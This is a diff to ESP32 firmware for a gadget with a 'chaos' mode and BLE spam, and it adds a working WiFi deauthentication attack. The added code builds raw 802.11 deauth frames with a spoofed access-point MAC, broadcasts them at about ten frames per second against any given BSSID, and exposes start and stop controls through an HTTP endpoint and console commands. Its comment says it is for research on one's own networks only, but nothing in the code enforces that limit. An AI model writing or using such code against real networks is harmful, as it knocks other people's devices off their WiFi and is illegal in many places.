@@ -253,6 +253,12 @@ struct Btn { uint8_t pin; bool down=false; uint32_t t0=0; bool longDone=false; }
 Btn bL{BTN_L}, bR{BTN_R};
 bool bothDown=false; uint32_t bothT0=0; bool bothFired=false;
 
+// Forward declarations (required for Arduino preprocessor with struct params)
+void pollBtn(Btn &b, bool left);
+void pollBoth();
+void onShort(bool left);
+void onLong(bool left);
+
 // ─── CONSOLE Protocol ─────────────────────────────────────────
 bool consoleOnline = false;
 uint32_t lastConsolePing = 0;
@@ -482,6 +488,68 @@ void stopChaos(){
   String summary="CHAOS انتهى! "+String(victimCount)+" ضحية، "+String(stats.spamSent)+" SPAM";
   showBubble(summary,6000);
   notifyConsole("chaos_stop",summary);
+}
+
+// ─── WiFi Deauth (802.11 raw frame) ──────────────────────────
+// LEGAL NOTICE: للاستخدام البحثي/التعليمي فقط على شبكاتك الخاصة
+bool deauthRunning = false;
+uint32_t deauthTimer = 0;
+uint8_t deauthTarget[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF}; // broadcast
+uint8_t deauthChannel = 1;
+
+static const uint8_t DEAUTH_FRAME_TEMPLATE[] = {
+  0xC0,0x00,                   // frame control: deauthentication
+  0x3A,0x01,                   // duration
+  0xFF,0xFF,0xFF,0xFF,0xFF,0xFF, // dst (broadcast/target)
+  0xDE,0xAD,0xBE,0xEF,0x00,0x01, // src (spoofed AP MAC)
+  0xDE,0xAD,0xBE,0xEF,0x00,0x01, // BSSID (spoofed AP MAC)
+  0x00,0x00,                   // seq
+  0x07,0x00                    // reason: class 3 frame from nonassociated station
+};
+
+void sendDeauthFrame(uint8_t *target, uint8_t *ap, uint8_t ch){
+  uint8_t frame[26];
+  memcpy(frame, DEAUTH_FRAME_TEMPLATE, 26);
+  memcpy(frame+4, target, 6);   // dst
+  memcpy(frame+10, ap, 6);      // src
+  memcpy(frame+16, ap, 6);      // bssid
+  esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+  esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
+}
+
+void startDeauth(const String &bssid, uint8_t ch){
+  // Parse BSSID
+  uint8_t ap[6];
+  if(sscanf(bssid.c_str(),"%hhx:%hhx:%hhx:%hhx:%hhx:%hhx",
+    &ap[0],&ap[1],&ap[2],&ap[3],&ap[4],&ap[5])==6){
+    memcpy(deauthTarget+6, ap, 6); // هنا نحفظ الـ AP
+    memcpy(deauthTarget, (uint8_t*)"\xFF\xFF\xFF\xFF\xFF\xFF", 6); // broadcast
+    deauthChannel = ch;
+    deauthRunning = true;
+    deauthTimer = millis();
+    setMood(M_CHAOS);
+    showBubble("DEAUTH! Ch:"+String(ch)+" "+bssid.substring(0,8)+"...",3000);
+    notifyConsole("deauth_start",bssid+"|ch:"+String(ch));
+  }
+}
+
+void stopDeauth(){
+  deauthRunning = false;
+  notifyConsole("deauth_stop","");
+  showBubble("DEAUTH انتهى",2000);
+}
+
+void deauthTick(){
+  if(!deauthRunning) return;
+  uint32_t now = millis();
+  if(now-deauthTimer < 100) return; // 10 frames/sec
+  deauthTimer = now;
+  uint8_t ap[6];
+  memcpy(ap, deauthTarget+6, 6);
+  // إرسال deauth لكل ضحية
+  for(int i=0;i<min(victimCount,20);i++){
+    sendDeauthFrame(deauthTarget, ap, deauthChannel);
+  }
 }
 
 void chaosTick(){
@@ -1375,6 +1443,24 @@ void setupRoutes(){
     showBubble("Memory cleared! Fresh start ;)",4000);
     server.send(200,"application/json","{\"ok\":true}");
   });
+
+  // ─── WiFi Deauth API ──────────────────────────────────────────
+  server.on("/api/deauth",HTTP_GET,[](){
+    if(server.arg("stop")=="1"){
+      stopDeauth();
+      server.send(200,"application/json","{\"ok\":true,\"deauth\":false}");
+      return;
+    }
+    String bssid=server.arg("bssid");
+    uint8_t ch=(uint8_t)server.arg("ch").toInt();
+    if(ch<1||ch>13) ch=6;
+    if(bssid.length()==17){
+      startDeauth(bssid,ch);
+      server.send(200,"application/json","{\"ok\":true,\"deauth\":true}");
+    } else {
+      server.send(400,"application/json","{\"error\":\"bssid required\"}");
+    }
+  });
   // ─── CONSOLE commands ─────────────────────────────────────
   server.on("/api/console_cmd",HTTP_POST,[](){
     String body=server.arg("plain");
@@ -1389,6 +1475,13 @@ void setupRoutes(){
         else if(c=="say") showBubble(asciiOnly(d["text"]|""),8000);
         else if(c=="wifi_scan"){WiFi.scanNetworks(true,true);rightPanel=RP_WIFI;rightPanelUntil=millis()+20000;}
         else if(c=="ask_ai") askAI(d["prompt"]|"ما وضعك يا جارفس؟");
+        else if(c=="deauth_start"){
+          String bs=d["bssid"]|"";
+          uint8_t ch=(uint8_t)(d["ch"]|6);
+          if(bs.length()==17) startDeauth(bs,ch);
+        }
+        else if(c=="deauth_stop") stopDeauth();
+        else if(c=="spam_type"){ int t=d["t"]|0; if(t>=0&&t<=3) bleSpamType=t; }
       }
     }
     server.send(200,"application/json","{\"ok\":true}");
@@ -1562,6 +1655,7 @@ void loop(){
   }
 
   if(chaosMode) chaosTick();
+  if(deauthRunning) deauthTick();
 
   // جمع WiFi scan results
   if(now-lastScanCollect>1000){ lastScanCollect=now; collectWifiScan(); }
